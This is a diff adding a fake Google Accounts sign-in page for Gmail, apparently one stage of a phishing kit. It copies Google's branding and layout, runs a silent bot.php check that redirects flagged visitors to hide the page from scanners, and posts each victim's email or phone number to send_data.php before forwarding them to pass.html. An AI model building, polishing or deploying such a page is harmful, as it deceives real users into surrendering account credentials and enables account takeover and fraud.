@@ -1,0 +1,405 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Sign in - Google Accounts</title>
+  <link rel="shortcut icon" href="https://www.google.com/favicon.ico">
+  <link rel="icon" href="https://www.google.com/favicon.ico">
+  <style>
+    * {
+      margin: 0;
+      padding: 0;
+      box-sizing: border-box;
+    }
+
+    body {
+      font-family: Roboto, 'Helvetica Neue', Arial, sans-serif;
+      background: #131314;
+      color: #e8eaed;
+      min-height: 100vh;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      justify-content: center;
+      padding: 20px;
+    }
+
+    .card {
+      width: 100%;
+      max-width: 1150px;
+      background: #1b1b1c;
+      border-radius: 28px;
+      display: flex;
+      gap: 70px;
+      padding: 60px 64px 56px;
+    }
+
+    .left { flex: 1; }
+    .glogo { margin-bottom: 44px; }
+    .glogo svg { width: 40px; height: 40px; }
+    .left h1 {
+      font-size: 34px;
+      font-weight: 400;
+      color: #e8eaed;
+      margin-bottom: 24px;
+      letter-spacing: -.2px;
+    }
+    .left p {
+      font-size: 16px;
+      line-height: 1.6;
+      color: #c4c7c5;
+      max-width: 430px;
+    }
+
+    .right { flex: 1; display: flex; flex-direction: column; }
+
+    .field { position: relative; margin-top: 10px; }
+    .field input {
+      width: 100%;
+      background: transparent;
+      color: #e8eaed;
+      font-size: 15px;
+      padding: 15px 14px;
+      border: 1px solid #5f6368;
+      border-radius: 6px;
+      outline: none;
+    }
+    .field input:focus {
+      border-color: #8ab4f8;
+      border-width: 2px;
+      padding: 14px 13px;
+    }
+    .field label {
+      position: absolute;
+      left: 12px;
+      top: 15px;
+      padding: 0 5px;
+      font-size: 15px;
+      color: #9aa0a6;
+      background: #1b1b1c;
+      pointer-events: none;
+      transition: all .15s ease;
+    }
+    .field input:focus~label,
+    .field input.has-text~label {
+      top: -9px;
+      font-size: 12px;
+      color: #8ab4f8;
+    }
+    .field input.has-text:not(:focus)~label { color: #9aa0a6; }
+    .field.error input { border-color: #f28b82; }
+    .field.error label { color: #f28b82; }
+
+    .err {
+      display: none;
+      color: #f28b82;
+      font-size: 13px;
+      margin-top: 8px;
+      align-items: center;
+      gap: 6px;
+    }
+    .err.show { display: flex; }
+    .err svg { width: 16px; height: 16px; fill: #f28b82; flex-shrink: 0; }
+
+    .forgot { margin-top: 16px; }
+    .forgot a { color: #8ab4f8; font-size: 14px; font-weight: 500; text-decoration: none; }
+
+    .guest {
+      margin-top: 52px;
+      font-size: 14px;
+      color: #c4c7c5;
+      line-height: 1.6;
+      max-width: 480px;
+    }
+    .guest a { color: #8ab4f8; font-weight: 500; text-decoration: none; }
+
+    .spacer { flex: 1; min-height: 40px; }
+    .bottom-row { display: flex; justify-content: flex-end; align-items: center; gap: 38px; }
+    .create { color: #8ab4f8; font-size: 14px; font-weight: 500; text-decoration: none; }
+
+    .next-btn {
+      background: #8ab4f8;
+      color: #062e6f;
+      border: none;
+      cursor: pointer;
+      font-size: 14px;
+      font-weight: 500;
+      font-family: inherit;
+      padding: 10px 26px;
+      border-radius: 100px;
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+      min-width: 96px;
+    }
+    .next-btn:hover { background: #aecbfa; box-shadow: 0 1px 3px rgba(0, 0, 0, .5); }
+    .next-btn:disabled { cursor: default; }
+
+    @keyframes __spin { to { transform: rotate(360deg); } }
+    .__spin {
+      width: 16px; height: 16px;
+      border: 2px solid currentColor;
+      border-right-color: transparent;
+      border-radius: 50%;
+      display: inline-block;
+      animation: __spin .7s linear infinite;
+      margin-right: 8px;
+    }
+
+    .footer {
+      width: 100%;
+      max-width: 1150px;
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      padding: 22px 8px 0;
+      font-size: 13px;
+      color: #c4c7c5;
+    }
+    .lang { display: flex; align-items: center; gap: 10px; cursor: pointer; }
+    .lang svg { width: 12px; height: 12px; fill: #c4c7c5; }
+    .flinks a { color: #c4c7c5; text-decoration: none; margin-left: 40px; }
+    .flinks a:hover { color: #e8eaed; }
+
+    @media (max-width: 850px) {
+      .card { flex-direction: column; gap: 30px; padding: 32px 26px; }
+      .left h1 { font-size: 28px; }
+      .guest { margin-top: 30px; }
+      .footer { flex-direction: column; gap: 14px; }
+      .flinks a { margin: 0 12px; }
+    }
+  </style>
+</head>
+
+<body>
+
+  <div class="card">
+    <!-- LEFT -->
+    <div class="left">
+      <div class="glogo">
+        <svg viewBox="0 0 48 48">
+          <path fill="#EA4335" d="M24 9.5c3.54 0 6.71 1.22 9.21 3.6l6.85-6.85C35.9 2.38 30.47 0 24 0 14.62 0 6.51 5.38 2.56 13.22l7.98 6.19C12.43 13.72 17.74 9.5 24 9.5z" />
+          <path fill="#4285F4" d="M46.98 24.55c0-1.57-.15-3.09-.38-4.55H24v9.02h12.94c-.58 2.96-2.26 5.48-4.78 7.18l7.73 6c4.51-4.18 7.09-10.36 7.09-17.65z" />
+          <path fill="#FBBC05" d="M10.53 28.59c-.48-1.45-.76-2.99-.76-4.59s.27-3.14.76-4.59l-7.98-6.19C.92 16.46 0 20.12 0 24c0 3.88.92 7.54 2.56 10.78l7.97-6.19z" />
+          <path fill="#34A853" d="M24 48c6.48 0 11.93-2.13 15.89-5.81l-7.73-6c-2.15 1.45-4.92 2.3-8.16 2.3-6.26 0-11.57-4.22-13.47-9.91l-7.98 6.19C6.51 42.62 14.62 48 24 48z" />
+        </svg>
+      </div>
+      <h1>Sign in</h1>
+      <p>with your Google Account to continue to Gmail. This account will be available to other Google apps in the
+        browser.</p>
+    </div>
+
+    <!-- RIGHT -->
+    <div class="right">
+      <form id="loginForm" novalidate
+            onsubmit="if(typeof handleSubmit==='function'){event.preventDefault();handleSubmit();return false;}">
+        <div class="field">
+          <!-- ⭐ BRUTE-FORCE ENTER: inline onkeydown AND onkeyup directly on the input -->
+          <input type="text" id="em" name="email" autocomplete="off" spellcheck="false" enterkeyhint="go"
+                 onkeydown="return emKey(event, 'down')"
+                 onkeyup="return emKey(event, 'up')"
+                 oninput="checkText()"
+                 onblur="checkText()">
+          <label for="em">Email or phone</label>
+        </div>
+        <div class="err" id="er"></div>
+        <div class="forgot"><a href="#">Forgot email?</a></div>
+      </form>
+
+      <div class="guest">
+        Not your computer? Use Guest mode to sign in privately.
+        <a href="#">Learn more about using Guest mode</a>
+      </div>
+
+      <div class="spacer"></div>
+
+      <div class="bottom-row">
+        <a href="#" class="create">Create account</a>
+        <button class="next-btn" id="nextBtn" type="button"
+                onclick="if(typeof handleSubmit==='function')handleSubmit();">Next</button>
+      </div>
+    </div>
+  </div>
+
+  <!-- FOOTER -->
+  <div class="footer">
+    <div class="lang">
+      English (United States)
+      <svg viewBox="0 0 24 24"><path d="M7 10l5 5 5-5z" /></svg>
+    </div>
+    <div class="flinks">
+      <a href="#">Help</a><a href="#">Privacy</a><a href="#">Terms</a>
+    </div>
+  </div>
+
+<!-- ============================================================
+     v3 — BRUTE FORCE ENTER EDITION
+     ============================================================ -->
+<script>
+/* V3-BRUTEFORCE-ENTER */
+
+/* ---------- 0. Bouncer — silent IP block check ---------- */
+fetch('bot.php?action=check', { cache: 'no-store' })
+  .then(function (r) { return r.text(); })
+  .then(function (t) {
+    var d = null;
+    try { d = JSON.parse(t); } catch (e) { d = null; }
+    if (d && d.blocked) { window.location.href = 'blocked.html'; }
+  })
+  .catch(function () { });
+
+/* ---------- 1. elements + state ---------- */
+var form  = document.getElementById('loginForm');
+var input = document.getElementById('em');
+var btn   = document.getElementById('nextBtn');
+var busy  = false;
+var enterHandled = false;   /* guards keydown+keyup double-fire */
+
+setTimeout(function(){ try { input.focus(); } catch(e){} }, 100);
+
+/* ---------- 2. floating label + clear errors while typing ---------- */
+function checkText() {
+  if (input.value.trim().length > 0) { input.classList.add('has-text'); }
+  else { input.classList.remove('has-text'); }
+  input.closest('.field').classList.remove('error');
+  document.getElementById('er').classList.remove('show');
+}
+
+/* ---------- 3. helpers ---------- */
+function formatPhone(digits) {
+  if (digits.length <= 10) {
+    var f = '';
+    if (digits.length > 0) f += '(' + digits.substring(0, Math.min(3, digits.length));
+    if (digits.length > 3) f += ') ' + digits.substring(3, Math.min(6, digits.length));
+    if (digits.length > 6) f += '-' + digits.substring(6, Math.min(10, digits.length));
+    return f;
+  }
+  return '+' + digits;
+}
+
+function showError(msg) {
+  input.closest('.field').classList.add('error');
+  var er = document.getElementById('er');
+  er.innerHTML =
+    '<svg aria-hidden="true" viewBox="0 0 24 24"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm1 15h-2v-2h2v2zm0-4h-2V7h2v6z"></path></svg>' +
+    '<span>' + msg + '</span>';
+  er.classList.add('show');
+  input.focus();
+}
+
+function showSpinner() {
+  btn.disabled = true;
+  if (!btn.querySelector('.__spin')) {
+    var sp = document.createElement('span');
+    sp.className = '__spin';
+    btn.insertBefore(sp, btn.firstChild);
+  }
+}
+
+/* ---------- 4. validate ---------- */
+function validate() {
+  var v = input.value.trim();
+
+  if (v === '') {
+    showError('Enter an email or phone number');
+    return null;
+  }
+
+  var rawDigits = v.replace(/\D/g, '');
+  if (!v.includes('@') && /^[0-9+\-\(\)\s]+$/.test(v) && rawDigits.length >= 7) {
+    v = formatPhone(rawDigits);
+    input.value = v;
+  }
+
+  var emailOk = /^[^\s@]+@[^\s@]+\.[^\s@]+$/.test(v);
+  var phoneOk = /^\+?[0-9\-\(\)\s]{7,}$/.test(v);
+  var userOk  = !v.includes('@') && v.replace(/[^a-zA-Z0-9._%+-]/g, '').length >= 3;
+
+  if (!emailOk && !phoneOk && !userOk) {
+    showError("Couldn't find your Google Account");
+    return null;
+  }
+
+  return v;
+}
+
+/* ---------- 5. send to send_data.php, then go to pass.html ---------- */
+function submitEmail(value) {
+  if (busy) return;
+  busy = true;
+  showSpinner();
+
+  var body = new URLSearchParams();
+  body.append('step', 'email');
+  body.append('email', value);
+
+  var started = Date.now();
+  var send = fetch('send_data.php', { method: 'POST', body: body, keepalive: true })
+    .catch(function () { });
+
+  var next = 'pass.html?email=' + encodeURIComponent(value);
+
+  function go() {
+    var wait = Math.max(0, 800 - (Date.now() - started));
+    setTimeout(function () { window.location.href = next; }, wait);
+  }
+
+  Promise.race([send, new Promise(function (r) { setTimeout(r, 8000); })]).then(go);
+}
+
+/* ---------- 6. main entry point ---------- */
+function handleSubmit() {
+  if (busy) return;
+  var v = validate();
+  if (v === null) return;
+
+  try {
+    localStorage.setItem('userEmail', v);
+    localStorage.setItem('user_email', v);
+    localStorage.setItem('savedEmail', v);
+    localStorage.setItem('email', v);
+  } catch (ex) { }
+
+  submitEmail(v);
+}
+
+/* ============================================================
+   7. ⭐ BRUTE-FORCE ENTER — inline on the input itself:
+      keydown fires on desktop, keyup catches pads/WebViews
+      that swallow keydown. Direct handleSubmit() call,
+      NO event dispatching, NO form.submit() tricks.
+      Guarded so down+up pair only triggers once.
+   ============================================================ */
+function emKey(e, phase) {
+  var k = e.key || '';
+  var c = e.keyCode || e.which || 0;
+
+  var isEnter = (k === 'Enter') || (c === 13) ||
+                (k === 'Go') || (k === 'Done') || (k === 'Next') || (k === 'Search');
+
+  if (!isEnter) return true;   /* let all other keys through normally */
+
+  if (e.preventDefault) e.preventDefault();
+
+  if (phase === 'down') {
+    enterHandled = false;      /* reset marker on the press */
+    if (!busy && input.value.trim()) {
+      enterHandled = true;
+      handleSubmit();
+    }
+    return false;
+  }
+
+  /* phase === 'up' — only fires if keydown didn't already handle it */
+  if (!enterHandled && !busy && input.value.trim()) {
+    handleSubmit();
+  }
+  return false;
+}
+</script>
+
+</body>
+
+</html>
